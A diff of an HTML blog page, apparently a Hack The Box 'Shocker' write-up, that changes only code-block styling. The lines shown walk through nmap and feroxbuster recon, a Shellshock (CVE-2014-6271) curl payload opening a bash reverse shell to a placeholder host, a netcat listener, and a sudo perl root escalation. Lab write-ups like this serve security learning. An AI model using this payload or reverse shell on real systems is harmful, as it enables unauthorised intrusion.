@@ -146,7 +146,7 @@
 </ol>
 <h2 id="1-recon">1. Recon</h2>
 <p>As usual, we start with an Nmap scan to identify open ports and services.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nmap -p- --min-rate <span style="color:#ae81ff">10000</span> -oA scans/nmap-alltcp 10.10.10.56
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nmap -p- --min-rate <span style="color:#ae81ff">10000</span> -oA scans/nmap-alltcp 10.10.10.56
 </span></span><span style="display:flex;"><span>Starting Nmap 7.91 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2021-05-16 06:29 EDT
 </span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.10.56
 </span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.025s latency<span style="color:#f92672">)</span>.
@@ -181,7 +181,7 @@
 </p>    
 <h2 id="2-web-recon">2. Web Recon</h2>
 <p>As we dont see anything interesting on the website, we can run a feroxbuster scan to find hidden directories.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ feroxbuster -u http://10.10.10.56 -f -n
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ feroxbuster -u http://10.10.10.56 -f -n
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span> ___  ___  __   __     __      __         __   ___
 </span></span><span style="display:flex;"><span>|__  |__  |__<span style="color:#f92672">)</span> |__<span style="color:#f92672">)</span> | /  <span style="color:#e6db74">`</span>    /  <span style="color:#ae81ff">\ \_</span>/ | |  <span style="color:#ae81ff">\ </span>|__
@@ -209,7 +209,7 @@
 </span></span></code></pre></div><p>This was the execution that showed more info, with flags <code>-f</code> to append / to each request&rsquo;s URL, this means that there would be more paths inside this matches and <code>-n</code> to not recurse.</p>
 <p>Next, we do this for every match we found.</p>
 <p>For the <code>/cgi-bin/</code> directory, we can try for .sh, .cgi and .pl files, because they are common in this kind of directories. Cgi-bin is a directory used to execute scripts on the server side.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ feroxbuster -u http://10.10.10.56/cgi-bin/ -x sh,cgi,pl
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ feroxbuster -u http://10.10.10.56/cgi-bin/ -x sh,cgi,pl
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span> ___  ___  __   __     __      __         __   ___
 </span></span><span style="display:flex;"><span>|__  |__  |__<span style="color:#f92672">)</span> |__<span style="color:#f92672">)</span> | /  <span style="color:#e6db74">`</span>    /  <span style="color:#ae81ff">\ \_</span>/ | |  <span style="color:#ae81ff">\ </span>|__
@@ -239,7 +239,7 @@
 </p>
 <p>Going to the website with burp and capturing the request, we can see that the user.sh file is being executed and in this case this is the command <code>uptime</code>.</p>
 <p>This would be an example of <code>uptime</code>:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ uptime
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ uptime
 </span></span><span style="display:flex;"><span> 07:08:38 up <span style="color:#ae81ff">5</span> days, 16:27, <span style="color:#ae81ff">35</span> users,  load average: 0.00, 0.08, 0.18
 </span></span></code></pre></div><h2 id="3-cve-2014-6271">3. CVE-2014-6271</h2>
 <p>After a bit of researching, I found this <a href="https://pentesterlab.com/exercises/cve-2014-6271">interesting CVE</a>.</p>
@@ -250,12 +250,12 @@
 {: .prompt-info }</p>
 </blockquote>
 <!-- markdownlint-restore -->
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ curl -H <span style="color:#e6db74">&#34;User-Agent: () { :;}; /bin/bash -i &gt;&amp; /dev/tcp/&lt;ip&gt;/&lt;port&gt; 0&gt;&amp;1&#34;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ curl -H <span style="color:#e6db74">&#34;User-Agent: () { :;}; /bin/bash -i &gt;&amp; /dev/tcp/&lt;ip&gt;/&lt;port&gt; 0&gt;&amp;1&#34;</span>
 </span></span></code></pre></div><p>Now, we just listen to that port on the attacker machine and we will get a shell.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nc -lvnp &lt;port&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nc -lvnp &lt;port&gt;
 </span></span></code></pre></div><h1 id="4-privilege-escalation">4. Privilege Escalation</h1>
 <p>After getting a shell, we can see that we are the user <code>shelly</code>. So we can run <code>sudo -l</code> to see what we can run as root.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>shelly@Shocker:/home/shelly$ sudo -l
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>shelly@Shocker:/home/shelly$ sudo -l
 </span></span><span style="display:flex;"><span>Matching Defaults entries <span style="color:#66d9ef">for</span> shelly on Shocker:
 </span></span><span style="display:flex;"><span>    env_reset, mail_badpass,
 </span></span><span style="display:flex;"><span>    secure_path<span style="color:#f92672">=</span>/usr/local/sbin<span style="color:#ae81ff">\:</span>/usr/local/bin<span style="color:#ae81ff">\:</span>/usr/sbin<span style="color:#ae81ff">\:</span>/usr/bin<span style="color:#ae81ff">\:</span>/sbin<span style="color:#ae81ff">\:</span>/bin<span style="color:#ae81ff">\:</span>/snap/bin
@@ -270,7 +270,7 @@
 {: .prompt-tip }</p>
 </blockquote>
 <!-- markdownlint-restore -->
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>shelly@Shocker:/home/shelly$ sudo perl -e <span style="color:#e6db74">&#39;exec &#34;/bin/sh&#34;;&#39;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>shelly@Shocker:/home/shelly$ sudo perl -e <span style="color:#e6db74">&#39;exec &#34;/bin/sh&#34;;&#39;</span>
 </span></span></code></pre></div><p>Now we can read the root flag.</p>
 <p>Done !!</p>
 
